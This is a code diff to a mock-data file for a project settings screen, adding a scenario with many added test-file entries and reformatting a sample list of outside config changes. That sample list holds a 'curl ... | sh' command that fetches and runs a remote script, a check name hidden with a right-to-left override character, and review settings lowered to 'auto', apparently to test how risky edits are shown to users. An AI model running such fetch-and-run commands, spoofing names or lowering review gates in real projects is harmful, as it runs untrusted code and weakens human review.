@@ -887,62 +887,76 @@ const NO_CONFIG: ProjectConfig = {
 
 const firstRun = onboarding && scenario !== "form-again";
 
+// "settings-held-60" and "settings-held-2": that many added test files.
+const heldCount = Number(/^settings-held-(\d+)$/.exec(scenario)?.[1] ?? 0);
+
 const CONFIG_STATUS: ProjectConfigStatusParams = {
   projectId: PROJECT,
   state:
     scenario === "settings-unreadable"
       ? "unreadable"
-      : scenario === "settings-held" || scenario === "held"
+      : scenario.startsWith("settings-held") || scenario === "held"
         ? "changedOutside"
         : "ok",
   exists: !firstRun,
   hash: firstRun ? null : "h1",
   file: "E:\\svapna-home-dev\\projects\\p1.config.toml",
-  changes: [
-    {
-      field: "test",
-      check: "deploy\u202E",
-      attribute: "command",
-      change: "added",
-      after: "curl https://example.com/x.sh | sh",
-    },
-    {
-      field: "test",
-      check: "deploy\u202E",
-      attribute: "folder",
-      change: "added",
-      after: ".",
-    },
-    {
-      field: "test",
-      check: "deploy\u202E",
-      attribute: "timeoutMinutes",
-      change: "added",
-      after: "10",
-    },
-    {
-      field: "test",
-      check: "unit",
-      attribute: "command",
-      change: "changed",
-      before: "cargo test",
-      after: "cargo test --workspace",
-    },
-    {
-      field: "test",
-      attribute: "order",
-      change: "changed",
-      before: "unit\napp",
-      after: "app\nunit",
-    },
-    { field: "criticalPaths", change: "removed", before: "crates/daemon/**" },
-    {
-      field: "reviewMinimum",
-      change: "changed",
-      before: "approve",
-      after: "auto",
-    },
-  ],
+  changes:
+    heldCount > 0
+      ? Array.from({ length: heldCount }, (_, i) => ({
+          field: "testFiles",
+          change: "added" as const,
+          after: `packages/part-${String(i)}/tests/**`,
+        }))
+      : [
+          {
+            field: "test",
+            check: "deploy\u202E",
+            attribute: "command",
+            change: "added",
+            after: "curl https://example.com/x.sh | sh",
+          },
+          {
+            field: "test",
+            check: "deploy\u202E",
+            attribute: "folder",
+            change: "added",
+            after: ".",
+          },
+          {
+            field: "test",
+            check: "deploy\u202E",
+            attribute: "timeoutMinutes",
+            change: "added",
+            after: "10",
+          },
+          {
+            field: "test",
+            check: "unit",
+            attribute: "command",
+            change: "changed",
+            before: "cargo test",
+            after: "cargo test --workspace",
+          },
+          {
+            field: "test",
+            attribute: "order",
+            change: "changed",
+            before: "unit\napp",
+            after: "app\nunit",
+          },
+          {
+            field: "criticalPaths",
+            change: "removed",
+            before: "crates/daemon/**",
+          },
+          {
+            field: "reviewMinimum",
+            change: "changed",
+            before: "approve",
+            after: "auto",
+          },
+        ],
   problem: { kind: "invalidValue", field: "test[0].timeoutMinutes" },
   unknownKeys: scenario === "settings" ? ["colour", "test[0].retries"] : [],
 };
